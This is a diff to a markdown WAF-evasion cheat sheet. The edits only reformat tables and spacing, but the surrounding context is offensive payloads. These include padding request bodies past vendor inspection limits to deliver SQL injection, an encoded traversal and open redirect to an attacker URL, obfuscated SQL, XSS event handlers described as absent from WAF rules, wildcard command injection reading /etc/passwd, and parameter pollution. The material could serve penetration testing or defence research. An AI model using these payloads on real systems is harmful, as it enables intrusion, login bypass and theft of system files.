@@ -30,7 +30,7 @@ GET /viewpost/%2f%2e%09%2e%5c%2f%2e%09%2e%5c%2fredirect%3fu=https:%2f%2fattacker
 WAFs inspect request bodies up to a limit. Front-load garbage to push real payload past inspection window.
 
 | WAF | Default Limit | Notes |
-| -----|--------------|-------|
+| ----- | -------------- | ------- |
 | AWS WAF | 8KB | Configurable to 64KB per rule group |
 | Cloudflare | 128KB (free) | Plan-dependent |
 | Akamai | 8–64KB | Kona Site Defender varies |
@@ -41,11 +41,13 @@ WAFs inspect request bodies up to a limit. Front-load garbage to push real paylo
 | Barracuda | 64KB | WAF-as-a-Service may differ |
 
 **JSON:**
+
 ```json
 {"padding":"AAAAAA...256KB...AAAAAA","username":"admin","password":"' OR 1=1--"}
 ```
 
 **URL-encoded:**
+
 ```
 padding=AAAAAA...256KB...AAAAAA&username=admin&password=%27+OR+1%3D1--
 ```
@@ -53,7 +55,7 @@ padding=AAAAAA...256KB...AAAAAA&username=admin&password=%27+OR+1%3D1--
 **Escalation:**
 
 | Attempt | Size |
-|---------|------|
+| --------- | ------ |
 | 1 | 256KB |
 | 2 | 512KB |
 | 3 | 1MB |
@@ -93,6 +95,7 @@ SELECT CHAR(97)+CHAR(100)+CHAR(109)+CHAR(105)+CHAR(110)  -- 'admin'
 ## Tier 3: Case & Comment Manipulation
 
 **SQL:**
+
 ```
 # Case randomization
 SeLeCt * FrOm users WhErE id=1
@@ -108,6 +111,7 @@ SELECT%09*%09FROM  (tab)    SELECT%0A*%0AFROM  (newline)
 ```
 
 **XSS event handlers not in WAF rulesets:**
+
 ```
 ontoggle        <details open ontoggle=alert(1)>
 onpointerover   <div onpointerover=alert(1)>x</div>
@@ -117,6 +121,7 @@ onscrollend     <div style="overflow:auto;height:1px" onscrollend=alert(1)><br><
 ```
 
 **Command injection:**
+
 ```
 # Wildcards
 cat /et?/pa??wd
@@ -193,7 +198,7 @@ username=admin&username=admin' OR 1=1--
 ```
 
 | Framework | Duplicate Param Behavior |
-|-----------|-------------------------|
+| ----------- | ------------------------- |
 | PHP/Apache | Uses LAST |
 | ASP.NET/IIS | Concatenates all with comma |
 | JSP/Tomcat | Uses FIRST |
